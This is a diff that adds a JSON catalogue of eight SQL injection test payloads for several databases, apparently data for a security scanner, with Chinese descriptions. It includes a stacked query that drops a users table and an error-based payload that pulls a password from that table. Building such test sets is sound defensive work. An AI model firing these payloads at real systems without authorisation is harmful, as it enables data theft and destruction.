@@ -1,0 +1,78 @@
+{
+  "name": "SQL Injection Test Cases",
+  "version": "1.0.0",
+  "test_cases": [
+    {
+      "id": "sqli-001",
+      "name": "Basic Single Quote Error",
+      "payload": "'",
+      "type": "error-based",
+      "database": ["mysql", "postgresql", "mssql", "oracle"],
+      "description": "单引号闭合测试",
+      "severity": "CRITICAL"
+    },
+    {
+      "id": "sqli-002",
+      "name": "Union Select NULL",
+      "payload": "' UNION SELECT NULL-- ",
+      "type": "union-based",
+      "database": ["mysql", "postgresql", "mssql"],
+      "description": "联合查询注入",
+      "severity": "CRITICAL"
+    },
+    {
+      "id": "sqli-003",
+      "name": "MySQL Time-Based",
+      "payload": "' AND (SELECT * FROM (SELECT(SLEEP(5)))a)-- ",
+      "type": "time-based",
+      "database": ["mysql"],
+      "description": "MySQL 时间盲注",
+      "severity": "HIGH"
+    },
+    {
+      "id": "sqli-004",
+      "name": "PostgreSQL Time-Based",
+      "payload": "' AND pg_sleep(5)-- ",
+      "type": "time-based",
+      "database": ["postgresql"],
+      "description": "PostgreSQL 时间盲注",
+      "severity": "HIGH"
+    },
+    {
+      "id": "sqli-005",
+      "name": "Boolean-Based True",
+      "payload": "' AND '1'='1",
+      "type": "boolean-based",
+      "database": ["mysql", "postgresql", "mssql", "oracle"],
+      "description": "布尔真条件测试",
+      "severity": "HIGH"
+    },
+    {
+      "id": "sqli-006",
+      "name": "Boolean-Based False",
+      "payload": "' AND '1'='2",
+      "type": "boolean-based",
+      "database": ["mysql", "postgresql", "mssql", "oracle"],
+      "description": "布尔假条件测试",
+      "severity": "HIGH"
+    },
+    {
+      "id": "sqli-007",
+      "name": "Stacked Query",
+      "payload": "'; DROP TABLE users-- ",
+      "type": "stacked",
+      "database": ["mssql", "postgresql"],
+      "description": "堆叠查询注入",
+      "severity": "CRITICAL"
+    },
+    {
+      "id": "sqli-008",
+      "name": "Extract Value",
+      "payload": "' AND EXTRACTVALUE(1, CONCAT(0x5c, (SELECT password FROM users LIMIT 1)))-- ",
+      "type": "error-based",
+      "database": ["mysql"],
+      "description": "MySQL 报错注入",
+      "severity": "CRITICAL"
+    }
+  ]
+}
